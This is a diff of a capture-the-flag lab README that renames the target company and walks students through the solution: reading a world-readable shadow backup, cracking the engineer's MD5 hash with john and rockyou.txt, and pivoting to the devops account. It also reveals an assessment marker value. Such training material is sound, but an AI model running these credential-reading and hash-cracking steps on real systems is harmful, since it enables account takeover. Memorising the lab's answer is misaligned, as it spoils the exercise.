@@ -1,15 +1,15 @@
-# Blackrock Dynamics: Hash Relay
+# Trailline: Hash Relay
 
 ## Overview
 
-Students exploit a credential relay chain on a Blackrock Dynamics server. A world-readable shadow backup exposes a weak MD5 hash for the engineer account. After cracking it, the student finds DevOps credentials stored in the engineer's home directory and pivots to the devops account to capture the flag.
+Students exploit a credential relay chain on a Trailline server. A world-readable shadow backup exposes a weak MD5 hash for the engineer account. After cracking it, the student finds DevOps credentials stored in the engineer's home directory and pivots to the devops account to capture the flag.
 
 ## Architecture
 
 ```
 ┌─────────────┐                     ┌──────────────┐
 │   Student    │ ──── SSH:22 ─────▶ │    target     │
-│   (Kali VM)  │                    │ (blackrock)   │
+│   (Kali VM)  │                    │ (trailline)   │
 └─────────────┘                     └──────────────┘
                                      User: operator
                                      Goal: devops
@@ -20,7 +20,7 @@ Students exploit a credential relay chain on a Blackrock Dynamics server. A worl
 ```
 operator (initial access)
     │
-    ├── /opt/blackrock/backups/shadow.bak (world-readable)
+    ├── /opt/trailline/backups/shadow.bak (world-readable)
     │       └── engineer hash (MD5, weak password)
     │
     ▼
@@ -47,14 +47,14 @@ ssh operator@<target_ip>
 ### Step 2: Discover the Shadow Backup
 
 ```bash
-ls -la /opt/blackrock/backups/
-cat /opt/blackrock/backups/shadow.bak
+ls -la /opt/trailline/backups/
+cat /opt/trailline/backups/shadow.bak
 ```
 
 The shadow.bak file is world-readable (644); this is the vulnerability. Note the assessment marker file as well:
 
 ```bash
-cat /opt/blackrock/backups/assessment_marker.txt
+cat /opt/trailline/backups/assessment_marker.txt
 # h4sh_r3l4y
 ```
 
@@ -63,7 +63,7 @@ cat /opt/blackrock/backups/assessment_marker.txt
 Extract and crack the engineer hash using john:
 
 ```bash
-grep engineer /opt/blackrock/backups/shadow.bak > /tmp/engineer_hash.txt
+grep engineer /opt/trailline/backups/shadow.bak > /tmp/engineer_hash.txt
 john --wordlist=/usr/share/wordlists/rockyou.txt /tmp/engineer_hash.txt
 john --show /tmp/engineer_hash.txt
 ```
